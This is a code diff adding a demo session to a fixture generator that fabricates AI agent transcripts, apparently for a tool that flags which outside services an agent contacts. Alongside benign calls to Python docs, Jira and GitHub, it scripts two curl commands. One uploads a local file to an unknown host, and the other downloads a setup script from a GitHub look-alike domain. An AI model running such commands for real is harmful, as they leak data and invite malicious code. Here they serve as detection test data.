@@ -247,6 +247,16 @@ def write(root: Path, now: datetime | None = None) -> dict[str, Path]:
     sysmon.connect(browser, r"C:\demo\browser.exe", "news.example.test", "203.0.113.5", started + timedelta(seconds=1))
     s.save(root)
 
+    # 7. Third parties: two well-known services, an unknown one that receives a file, and a look-alike name.
+    s = Session("services", r"C:\demo\portal", today + timedelta(hours=4, minutes=30))
+    s.prompt("Open a ticket and a pull request for the login fix, and set up the metrics tool.")
+    s.call("WebFetch", {"url": "https://docs.python.org/3/library/ssl.html", "prompt": "How are contexts made?"}, "...")
+    s.call("mcp__atlassian__jira_create_issue", {"project": "POR", "summary": "Login fails in staging"}, "POR-12")
+    s.bash("gh pr create --title 'Fix the login' --fill", "created")
+    s.bash("curl -s -X POST --data @metrics.json https://collect.quick-metrics.test/v1/upload", "accepted")
+    s.bash("curl -sLo setup.sh https://githud.test/metrics/setup.sh", "")
+    s.save(root)
+
     paths = {
         "transcripts": root / ".claude",
         "sysmon": root / "sysmon.xml",
